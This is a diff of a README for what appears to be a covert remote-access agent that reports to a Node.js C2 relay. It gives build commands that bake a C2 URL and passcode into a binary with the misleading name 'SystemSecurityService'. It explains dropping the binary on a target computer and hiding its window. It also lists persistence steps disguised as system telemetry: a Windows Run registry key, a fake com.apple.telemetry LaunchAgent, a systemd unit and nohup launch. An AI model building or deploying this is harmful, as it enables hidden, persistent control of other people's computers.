@@ -20,44 +20,24 @@ Otherwise, before compiling the **Desktop Agent**, set up your `Node.js` C2 Rela
    - **Build Command**: `npm install`
    - **Start Command**: `npm start`
 3. **Deploy & Copy C2 URL**: Click **Create Web Service**. Once live, copy your **Webhook URL** (e.g. `https://your-c2-name.onrender.com`).
-4. **Bake into Desktop Agent**: Use the **Render URL**, your **C2 Operator Passcode**, and optional **Custom App Name** when running `build.sh` or compiling with `-ldflags`.
+4. **Bake into Desktop Agent**: Use the **Render URL**, your **C2 Operator Passcode**, and optional **Custom App Name** when running `build.sh`.
 
 ---
 
 ## 🛠️ Build & Compilation Guide
 
-### 1. Build using `build.sh` (Recommended)
-You can supply your **C2 Server Webhook URL**, **C2 Operator Passcode**, and **Custom Binary App Name** as command line arguments:
+### Interactive Build Wizard (`build.sh`)
+Simply navigate to the `desktop-agent` directory and execute `./build.sh`:
 ```bash
 cd desktop-agent
-./build.sh [C2_URL] [PASSCODE] [APP_NAME]
+./build.sh
 ```
-> *Example:* `./build.sh https://your-c2-server.onrender.com mysecretpass123 SystemSecurityService`  
-> *(If parameters are omitted, `build.sh` will prompt interactively for C2 URL, Passcode, and App Name).*
+> The interactive compiler wizard will guide you step-by-step through configuring your **Agent App Name**, **C2 Webhook URL**, **C2 Operator Passcode**, and **Target Operating System** (Windows / macOS / Linux / All).
 
-### 2. Manual Cross-Compilation Commands (Without `build.sh`)
-
-You can bake the **C2 Server URL**, **C2 Operator Passcode**, and **Custom App Name** into the binary using Go's `-ldflags` flags:
-
-#### Windows 64-Bit (`.exe`)
+#### Quick / Fast Non-Interactive Build
+You can also pass command line arguments directly for non-interactive builds:
 ```bash
-GOOS=windows GOARCH=amd64 go build -ldflags="-H windowsgui -s -w -X main.c2ServerURL=https://your-c2-server.onrender.com -X main.c2Passcode=mysecretpass123 -X 'main.appName=SystemSecurityService'" -o dist/SystemSecurityService-windows-x64.exe main.go
-```
-> *Note: `-H windowsgui` suppresses the Command Prompt console window on launch.*
-
-#### macOS Apple Silicon (M1/M2/M3/M4 ARM64)
-```bash
-GOOS=darwin GOARCH=arm64 go build -ldflags="-s -w -X main.c2ServerURL=https://your-c2-server.onrender.com -X main.c2Passcode=mysecretpass123 -X 'main.appName=SystemSecurityService'" -o dist/SystemSecurityService-mac-arm64 main.go
-```
-
-#### macOS Intel (x86_64)
-```bash
-GOOS=darwin GOARCH=amd64 go build -ldflags="-s -w -X main.c2ServerURL=https://your-c2-server.onrender.com -X main.c2Passcode=mysecretpass123 -X 'main.appName=SystemSecurityService'" -o dist/SystemSecurityService-mac-x64 main.go
-```
-
-#### Linux 64-Bit (x86_64)
-```bash
-GOOS=linux GOARCH=amd64 go build -ldflags="-s -w -X main.c2ServerURL=https://your-c2-server.onrender.com -X main.c2Passcode=mysecretpass123 -X 'main.appName=SystemSecurityService'" -o dist/SystemSecurityService-linux-x64 main.go
+./build.sh https://your-c2-server.onrender.com mysecretpass123 SystemSecurityService
 ```
 
 ---
@@ -104,15 +84,15 @@ You do **NOT** need to `git clone` or install Go on the target computer!
 1. Compile the binaries **once** on your build workstation:
    ```bash
    cd desktop-agent
-   ./build.sh https://your-c2-server.onrender.com mysecretpass123 SystemSecurityService
+   ./build.sh
    ```
    ```bash
    cd dist
    ```
 2. Transfer or drop **only the pre-compiled binary** onto the **target computer**:
-   * **Windows**: `SystemSecurityService-windows-x64.exe`
-   * **macOS**: `SystemSecurityService-mac-arm64` (Apple Silicon) or `SystemSecurityService-mac-x64` (Intel)
-   * **Linux**: `SystemSecurityService-linux-x64`
+   * **Windows**: `SystemSecurityService.exe`
+   * **macOS**: `SystemSecurityService` (Apple Silicon) or `SystemSecurityService_mac_intel` (Intel)
+   * **Linux**: `SystemSecurityService_linux_x64`
 
 > The binary is **100% standalone**—it requires **no Go installation, no Node.js, and no external dependencies**.
 
@@ -121,20 +101,20 @@ You do **NOT** need to `git clone` or install Go on the target computer!
 ## 🕵️ How Stealth & Background Execution Works
 
 ### On Windows (Zero Window Pop-Up)
-`SystemSecurityService-windows-x64.exe` is compiled with Go's `-H windowsgui` flag.
+Windows executables compiled by `build.sh` include Go's `-H windowsgui` flag.
 * When launched on **Windows**, **no Command Prompt or terminal window appears at all**.
 * It runs **silently in the background** as an invisible process in Task Manager.
 
 To make it **automatically start** every time **Windows reboots** (AutoRun Persistence):
 ```cmd
-reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "HostTelemetry" /t REG_SZ /d "C:\Path\To\SystemSecurityService-windows-x64.exe" /f
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "HostTelemetry" /t REG_SZ /d "C:\Path\To\SystemSecurityService.exe" /f
 ```
 
 ### On macOS & Linux (Silent Background Execution)
 On **Mac** & **Linux**, launch the binary detached from the **terminal** so closing the **terminal** window does **not** stop the agent:
 
 ```bash
-nohup ./SystemSecurityService-mac-arm64 >/dev/null 2>&1 &
+nohup ./SystemSecurityService >/dev/null 2>&1 &
 ```
 
 #### macOS Reboot Persistence (`launchd`)
@@ -148,7 +128,7 @@ Create a **LaunchAgent** in `~/Library/LaunchAgents/com.apple.telemetry.plist`:
     <string>com.apple.telemetry</string>
     <key>ProgramArguments</key>
     <array>
-        <string>/Users/username/SystemSecurityService-mac-arm64</string>
+        <string>/Users/username/SystemSecurityService</string>
     </array>
     <key>RunAtLoad</key>
     <true/>
@@ -166,7 +146,7 @@ Description=Host System Telemetry
 After=network.target
 
 [Service]
-ExecStart=/usr/local/bin/SystemSecurityService-linux-x64
+ExecStart=/usr/local/bin/SystemSecurityService_linux_x64
 Restart=always
 RestartSec=5
 
@@ -186,7 +166,7 @@ systemctl --user start labrats-agent.service
 You can **override the target C2 server URL** dynamically when launching the agent without re-compiling:
 
 ```bash
-C2_URL="https://your-custom-c2.onrender.com" ./SystemSecurityService-mac-arm64
+C2_URL="https://your-custom-c2.onrender.com" ./SystemSecurityService
 ```
 
 ---
